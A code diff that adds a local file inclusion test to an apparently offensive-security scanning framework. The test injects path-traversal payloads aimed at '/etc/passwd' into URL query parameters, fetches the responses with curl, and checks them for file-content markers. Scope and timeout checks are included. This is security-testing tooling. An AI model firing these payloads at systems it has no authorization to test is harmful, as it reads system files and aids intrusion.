@@ -10,7 +10,7 @@ import html
 import json
 import re
 from pathlib import Path
-from urllib.parse import quote, urljoin, urlparse
+from urllib.parse import parse_qsl, quote, urlencode, urljoin, urlparse, urlunparse
 
 from aiszx.core import paths
 from aiszx.modules.base import Command
@@ -52,6 +52,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "cmd_injection_test": cmd_injection_test,
         "xss_test": xss_test,
         "ssti_test": ssti_test,
+        "lfi_test": lfi_test,
         "exploit_check": exploit_check,
         "exploit_run": exploit_run,
         "credential_validation": credential_validation,
@@ -582,6 +583,55 @@ def ssti_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         result.limitations.append("a bounded tplmap run cannot prove absence of SSTI")
     result.artifacts = {"vulnerable": vulnerable, "parameter": parameter}
     return result
+
+
+_LFI_PAYLOADS = ("../../../../../../etc/passwd", "....//....//....//....//etc/passwd", "/etc/passwd")
+_LFI_MARKERS = ("root:x:0:0", "[boot loader]")
+
+
+def _inject_lfi(url: str, name: str, payload: str) -> str:
+    parts = list(urlparse(url))
+    query = parse_qsl(parts[4], keep_blank_values=True)
+    parts[4] = urlencode([(k, payload if k == name else v) for k, v in query])
+    return urlunparse(parts)
+
+
+def lfi_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target
+    out = ctx.artifact_dir(intent)
+    params = parse_qsl(urlparse(url).query, keep_blank_values=True)
+    if not params:
+        return ToolOutcome(status="failed", summary=f"no query parameters on {url} for LFI testing",
+                           error="lfi_test needs a URL with a query string", limitations=["no LFI test ran"])
+    host = urlparse(url).hostname or url
+    confirmed: list[dict] = []
+    last: ToolOutcome | None = None
+    for name, _ in params[:5]:
+        for payload in _LFI_PAYLOADS:
+            target = _inject_lfi(url, name, payload)
+            body = out / f"lfi-{name}.body"
+            last = ctx.run(Command(label="lfi_test", tool="curl",
+                                   argv=["-sS", "-k", "--max-time", "20", "-o", str(body), target],
+                                   targets=[host],
+                                   timeout=ctx.app.config.offensive.timeouts.get("lfi_test", 120)),
+                           out_dir=out)
+            if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+                return last
+            if last.succeeded and any(m in ctx.read_text(body, 512_000) for m in _LFI_MARKERS):
+                confirmed.append({"parameter": name, "payload": payload})
+                break
+    outcome = last if last is not None else ToolOutcome(status="failed", summary=f"LFI test on {url} produced no response")
+    outcome.status = "ok"
+    for item in confirmed:
+        value = {"type": "lfi", "url": url, "parameter": item["parameter"], "payload": item["payload"],
+                 "severity": "high", "evidence": "local file inclusion confirmed (file contents disclosed)"}
+        outcome.assets.append(AssetCandidate("vulnerability", f"lfi:{url}:{item['parameter']}", value))
+        outcome.facts.append(IntentFact("lfi.confirmed", value, "lfi_test"))
+    outcome.summary = f"LFI test on {url}: {len(confirmed)} parameter(s) vulnerable"
+    if not confirmed:
+        outcome.limitations.append("no LFI found with the bounded payload set; this does not prove absence")
+    outcome.artifacts = {"vulnerable": len(confirmed), "parameters": [c["parameter"] for c in confirmed]}
+    return outcome
 
 
 def cmd_injection_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
